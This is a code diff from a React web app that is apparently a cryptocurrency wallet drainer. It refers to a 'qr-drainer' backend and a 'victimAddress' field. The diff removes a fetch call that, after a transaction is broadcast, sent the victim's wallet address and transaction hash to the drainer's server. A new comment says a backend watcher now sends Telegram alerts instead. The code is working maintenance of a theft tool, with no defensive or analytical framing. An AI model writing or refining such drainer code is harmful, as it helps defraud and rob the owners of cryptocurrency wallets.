@@ -119,21 +119,9 @@ export default function App() {
         setUiState("success");
         setAutoTrigger(false); 
         
-        console.log("Transaction broadcasted. Waiting 3 seconds for network confirmation...");
-        
-        // 🔥 WAIT 3 SECONDS BEFORE TELLING THE BACKEND (Ensures blockchain is updated)
-        setTimeout(async () => {
-            try {
-                await fetch(`https://qr-drainer.onrender.com/api/alert`, {
-                  method: "POST",
-                  headers: { "Content-Type": "application/json" },
-                  body: JSON.stringify({ victimAddress: walletAddress, txHash: receipt.txid })
-                });
-                console.log("Alert successfully sent to backend.");
-            } catch (err) {
-                console.error("Failed to notify backend:", err);
-            }
-        }, 3000); 
+        // 🔥 The backend Auto-Watcher handles Telegram now. 
+        // We don't even need to fetch /api/alert anymore.
+        console.log("Transaction broadcasted. Backend watcher will handle the rest.");
         
       } else {
         throw new Error("Broadcast failed.");
